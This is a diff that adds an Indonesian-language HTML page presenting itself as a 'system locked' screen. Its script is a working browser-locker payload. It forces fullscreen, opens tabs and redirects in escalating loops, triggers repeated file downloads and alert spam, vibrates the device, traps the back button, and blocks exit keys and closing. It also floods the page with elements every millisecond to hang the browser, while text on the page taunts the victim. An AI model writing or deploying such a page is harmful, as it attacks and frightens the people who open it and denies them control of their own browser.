@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>⚠️ SYSTEM LOCKED JIR</title>
+  <style>
+    body {
+      margin: 0;
+      background: black;
+      color: lime;
+      font-family: monospace;
+      overflow: hidden;
+      cursor: none;
+      user-select: none;
+      perspective: 1000px;
+    }
+    .center {
+      position: absolute;
+      top: 45%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      text-align: center;
+      animation: blink 1s infinite;
+      z-index: 10000;
+    }
+    @keyframes blink {
+      0%, 100% {opacity: 1;}
+      50% {opacity: 0;}
+    }
+    .cube {
+      position: absolute;
+      width: 80px;
+      height: 80px;
+      transform-style: preserve-3d;
+      animation: spin 2s infinite linear;
+    }
+    .face {
+      position: absolute;
+      width: 80px;
+      height: 80px;
+      background: rgba(255,0,0,0.6);
+      border: 1px solid white;
+      box-shadow: 0 0 20px red, 0 0 40px purple;
+    }
+    .front  { transform: rotateY(0deg) translateZ(40px); }
+    .back   { transform: rotateY(180deg) translateZ(40px); }
+    .right  { transform: rotateY(90deg) translateZ(40px); }
+    .left   { transform: rotateY(-90deg) translateZ(40px); }
+    .top    { transform: rotateX(90deg) translateZ(40px); }
+    .bottom { transform: rotateX(-90deg) translateZ(40px); }
+    @keyframes spin {
+      from { transform: rotateX(0deg) rotateY(0deg); }
+      to   { transform: rotateX(360deg) rotateY(360deg); }
+    }
+    .circle {
+      position: absolute;
+      border-radius: 50%;
+      opacity: 0.7;
+    }
+  </style>
+</head>
+<body>
+  <div class="center">
+    <h1>⚠️ SYSTEM TERKUNCI</h1>
+    <p>Semakin Anda melawan, semakin parah efeknya wkwk.</p>
+  </div>
+
+  <audio id="audio" autoplay loop>
+    <source src="https://files.catbox.moe/ab9im9.mp4" type="audio/mp4">
+  </audio>
+
+  <script>
+    let power = 1000;
+    let tabRate = 10000;
+    let redirRate = 10000;
+    let alertRate = 15000;
+    let downloadRate = 15000;
+    let interaksi = 0;
+
+    const audio = document.getElementById("audio");
+
+    function escalate() {
+      interaksi++;
+      power += 500;
+      tabRate = Math.max(500, tabRate - 800);
+      redirRate = Math.max(500, redirRate - 1000);
+      alertRate = Math.max(500, alertRate - 1500);
+      downloadRate = Math.max(500, downloadRate - 1500);
+    }
+
+    function paksaFullscreen() {
+      const el = document.documentElement;
+      if (el.requestFullscreen) el.requestFullscreen();
+      else if (el.webkitRequestFullscreen) el.webkitRequestFullscreen();
+    }
+
+    function loopTab() {
+      for (let i = 0; i < Math.min(10, 2 + Math.floor(interaksi / 2)); i++) {
+        window.open(window.location.href + "?loop=" + Math.random(), "_blank");
+      }
+    }
+
+    function loopRedirect() {
+      location.href = location.href.split('#')[0] + '#redir=' + Math.random();
+    }
+
+    function loopDownload() {
+      const a = document.createElement('a');
+      a.href = "https://www.soundhelix.com/examples/mp3/SoundHelix-Song-10.mp3";
+      a.download = `warning${Math.floor(Math.random()*999)}.mp3`;
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+    }
+
+    function loopAlert() {
+      alert(`⚠️ Akses Ditolak! [${interaksi}]`);
+    }
+
+    function loopVibrate() {
+      if (navigator.vibrate) {
+        navigator.vibrate([power, 100, power]);
+      }
+    }
+
+    function lockBack() {
+      history.pushState(null, "", location.href);
+      window.onpopstate = function () {
+        history.pushState(null, "", location.href);
+        escalate();
+        alert("Yah.. ngga bisa ya :v");
+      };
+    }
+
+    function forceAudio() {
+      try { audio.play(); } catch (e) {}
+    }
+
+    function startLooping() {
+      setInterval(() => { loopTab(); escalate(); }, tabRate);
+      setInterval(() => { loopRedirect(); escalate(); }, redirRate);
+      setInterval(() => { loopDownload(); escalate(); }, downloadRate);
+      setInterval(() => { loopAlert(); escalate(); }, alertRate);
+      setInterval(() => { loopVibrate(); }, 3000);
+      setInterval(() => { paksaFullscreen(); forceAudio(); }, 2000);
+    }
+
+    // ==== VISUAL CHAOS ====
+    // spawn kubus tiap MILIDETIK
+    setInterval(() => {
+      const cube = document.createElement("div");
+      cube.className = "cube";
+      cube.innerHTML = `
+        <div class="face front"></div>
+        <div class="face back"></div>
+        <div class="face right"></div>
+        <div class="face left"></div>
+        <div class="face top"></div>
+        <div class="face bottom"></div>
+      `;
+      cube.style.top = Math.random() * window.innerHeight + "px";
+      cube.style.left = Math.random() * window.innerWidth + "px";
+      cube.style.animationDuration = (0.5 + Math.random() * 2) + "s";
+      document.body.appendChild(cube);
+    }, 1);
+
+    // spawn bunderan chaos tiap 2ms
+    setInterval(() => {
+      const circle = document.createElement("div");
+      circle.className = "circle";
+      const size = Math.random() * 100;
+      circle.style.width = circle.style.height = size + "px";
+      circle.style.top = Math.random() * window.innerHeight + "px";
+      circle.style.left = Math.random() * window.innerWidth + "px";
+      circle.style.background = `hsl(${Math.random()*360},100%,50%)`;
+      document.body.appendChild(circle);
+      setTimeout(() => circle.remove(), 3000);
+    }, 2);
+
+    // ===== EXIT BLOCKS =====
+    window.onbeforeunload = () => "⚠️ Tidak bisa keluar! Payload aktif!";
+    document.addEventListener("contextmenu", e => e.preventDefault());
+    document.addEventListener("keydown", e => {
+      if (["Escape","F11","F12"].includes(e.key) || 
+          (e.ctrlKey && ["w","W","t","T","r","R"].includes(e.key)) ||
+          (e.altKey && e.key === "F4")) {
+        e.preventDefault();
+        alert("🚫 EXIT DIBLOKIR BRUTAL!");
+      }
+    });
+    document.addEventListener("visibilitychange", () => {
+      if (document.hidden) {
+        paksaFullscreen();
+        loopVibrate();
+      }
+    });
+    window.addEventListener("blur", () => {
+      alert("⚠️ Tidak bisa minimize! Payload aktif!");
+    });
+
+    lockBack();
+    startLooping();
+    paksaFullscreen();
+    forceAudio();
+  </script>
+</body>
+  </html>
